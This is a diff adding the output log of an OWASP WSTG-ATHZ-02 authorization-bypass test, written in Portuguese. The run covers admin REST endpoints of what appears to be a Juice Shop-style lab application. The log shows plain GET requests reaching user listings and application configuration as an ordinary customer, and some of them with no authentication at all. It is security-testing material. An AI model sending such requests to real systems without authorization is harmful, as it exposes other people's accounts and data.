@@ -1,0 +1,41 @@
+==============================================================================
+TAREFA 5 - WSTG-ATHZ-02 (Bypassing Authorization Schema) - Admin Section
+==============================================================================
+[setup] Usuario comum criado: wstg_athz_1795721808@test.local (HTTP 201, role='customer')
+[setup] Token de usuario comum obtido (role='customer', len=745).
+
+------------------------------------------------------------------------------
+CENARIO (A) USUARIO COMUM AUTENTICADO (sem privilegio admin)
+------------------------------------------------------------------------------
+  [!] GET  /rest/admin/application-configuration            HTTP 200  ACESSO LIBERADO (sem checagem server-side)
+  [!] GET  /api/Users/                                      HTTP 200  ACESSO LIBERADO (sem checagem server-side)
+  [!] GET  /api/Users/1                                     HTTP 200  ACESSO LIBERADO (sem checagem server-side)
+  [!] GET  /rest/admin/application-version                  HTTP 200  ACESSO LIBERADO (sem checagem server-side)
+
+------------------------------------------------------------------------------
+CENARIO (B) SEM NENHUMA AUTENTICACAO
+------------------------------------------------------------------------------
+  [!] GET  /rest/admin/application-configuration            HTTP 200  ACESSO LIBERADO (sem checagem server-side)
+  [ok] GET  /api/Users/                                      HTTP 401  negado corretamente (401/403)
+  [ok] GET  /api/Users/1                                     HTTP 401  negado corretamente (401/403)
+  [!] GET  /rest/admin/application-version                  HTTP 200  ACESSO LIBERADO (sem checagem server-side)
+
+==============================================================================
+RESULTADO (reportado separadamente)
+==============================================================================
+  (A) Usuario COMUM autenticado: 4 endpoint(s) administrativo(s) acessivel(is):
+        - /rest/admin/application-configuration
+        - /api/Users/
+        - /api/Users/1
+        - /rest/admin/application-version
+  (B) SEM autenticacao          : 2 endpoint(s) administrativo(s) acessivel(is):
+        - /rest/admin/application-configuration
+        - /rest/admin/application-version
+
+CONCLUSAO (WSTG-ATHZ-02):
+  A API NAO aplica autorizacao server-side de forma consistente: um usuario
+  COMUM acessa funcoes administrativas (ex.: listagem de todos os usuarios e
+  configuracao da aplicacao) fazendo requisicoes REST diretas, contornando a
+  protecao que existe apenas na rota de front-end /#/administration.
+  Alem disso, parte dos endpoints responde ate SEM autenticacao alguma.
+  Veredito experimental: VERDADEIRO POSITIVO (bypass de autorizacao).
